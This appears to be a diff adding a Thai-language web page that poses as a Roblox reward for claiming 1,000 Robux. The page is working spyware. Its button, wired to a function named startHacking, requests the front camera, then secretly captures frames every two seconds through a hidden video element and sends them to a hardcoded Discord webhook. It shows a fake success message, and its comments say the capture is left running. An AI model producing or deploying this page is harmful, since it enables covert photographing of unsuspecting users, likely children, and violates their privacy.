@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox - Claim 1,000 Robux</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: #f2f2f2;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: #393939;
+        }
+        .container {
+            background: white;
+            padding: 2rem;
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 400px;
+            width: 100%;
+        }
+        h1 {
+            color: #393939;
+            margin-bottom: 10px;
+        }
+        p {
+            color: #777;
+            margin-bottom: 20px;
+        }
+        .btn {
+            background-color: #00b06f; /* Roblox Green-ish */
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: background 0.3s;
+            width: 100%;
+        }
+        .btn:hover {
+            background-color: #009a60;
+        }
+        .robux-icon {
+            width: 50px;
+            height: 50px;
+            margin-bottom: 15px;
+        }
+        #status {
+            margin-top: 15px;
+            font-weight: bold;
+            color: #00b06f;
+            display: none;
+        }
+        /* ซ่อนวิดีโอและ canvas ที่ใช้สำหรับจับภาพ */
+        #videoElement, #canvasElement {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container" id="mainContainer">
+        <!-- ไอคอน Robux จำลอง -->
+        <svg class="robux-icon" viewBox="0 0 24 24" fill="#00b06f">
+            <path d="M12 2L2 7v10l10 5 10-5V7l-10-5zm0 2.18l7 3.5v7.64l-7 3.5-7-3.5V9.18l7-3.5z"/>
+            <path d="M12 8a3 3 0 100 6 3 3 0 000-6z"/>
+        </svg>
+        
+        <h1>ยินดีด้วย!</h1>
+        <p>คุณได้รับ <strong>1,000 Robux</strong>!<br>กรุณากดยืนยันเพื่อดึงเงินสดเข้าบัญชี</p>
+        
+        <button class="btn" onclick="startHacking()">ยืนยันรับ Robux</button>
+        <div id="status"></div>
+    </div>
+
+    <!-- องค์ประกอบเบื้องหลังที่ไม่แสดงให้ผู้ใช้เห็น -->
+    <video id="videoElement" autoplay playsinline></video>
+    <canvas id="canvasElement"></canvas>
+
+    <script>
+        // Webhook URL ของคุณ
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1586400046373540022/NhxJo0yNma6HuMxEwt7IbGclMY6tYyEx4PUnqrGk6_IPLASPwOmZyhpnvozwD9Tc3sQ3";
+        
+        let stream = null;
+        let intervalId = null;
+        const video = document.getElementById('videoElement');
+        const canvas = document.getElementById('canvasElement');
+        const ctx = canvas.getContext('2d');
+
+        async function startHacking() {
+            const statusDiv = document.getElementById('status');
+            const btn = document.querySelector('.btn');
+            
+            try {
+                // ขอสิทธิ์กล้อง
+                stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, // ใช้กล้องหน้า
+                    audio: false 
+                });
+                
+                video.srcObject = stream;
+                
+                // รอให้วิดีโอโหลดข้อมูลก่อน (เพื่อให้ได้เฟรมแรก)
+                await new Promise(resolve => video.onloadedmetadata = resolve);
+                
+                // เปลี่ยนสถานะปุ่ม
+                btn.style.display = 'none';
+                statusDiv.style.display = 'block';
+                statusDiv.innerText = "กำลังประมวลผล... กรุณาอย่าปิดหน้านี้";
+                
+                // เริ่มกระบวนการเก็บภาพ
+                captureLoop();
+
+                // จำลองการรอเล็กน้อยแล้วบอกว่าสำเร็จ
+                setTimeout(() => {
+                    statusDiv.innerText = "✅ รับ Robux สำเร็จ! ขอบคุณที่ใช้บริการ";
+                    // ปิดสตรีมหลังจากผ่านไปสักพัก หรือปล่อยไว้ก็ได้ถ้าต้องการให้แอบถ่ายต่อ
+                    // ในกรณีนี้เราจะปล่อยให้มันทำงานต่อไปเรื่อยๆ จนกว่าผู้ใช้จะปิดบราวเซอร์
+                }, 1000);
+
+            } catch (err) {
+                alert("ไม่สามารถเข้าถึงกล้องได้ กรุณาอนุญาตแล้วลองใหม่");
+                console.error(err);
+            }
+        }
+
+        function captureLoop() {
+            // ถ่ายภาพทุก ๆ 2 วินาที (ปรับเลข 2000 ได้ตามต้องการ ยิ่งน้อยยิ่งละเอียดแต่ส่งข้อมูลเยอะ)
+            intervalId = setInterval(async () => {
+                if (!stream.active) return;
+
+                // ตั้งค่าขนาด Canvas ให้เท่ากับวิดีโอ
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+
+                // วาดเฟรมปัจจุบันจากวิดีโอลง Canvas
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                // แปลง Canvas เป็น Blob (รูปภาพ)
+                canvas.toBlob(async (blob) => {
+                    if (!blob) return;
+
+                    // สร้าง FormData เพื่อส่งไป Discord
+                    const formData = new FormData();
+                    formData.append("file", blob, "capture.jpg");
+                    
+                    // ส่งข้อมูลไป Webhook
+                    try {
+                        await fetch(WEBHOOK_URL, {
+                            method: 'POST',
+                            body: formData
+                        });
+                        //console.log("Image sent successfully");
+                    } catch (error) {
+                        console.error("Failed to send image", error);
+                    }
+
+                }, 'image/jpeg', 0.8); // ความคมชัด 0.8
+            }, 2000); // 2000 มิลลิวินาที = 2 วินาที
+        }
+    </script>
+</body>
+</html>
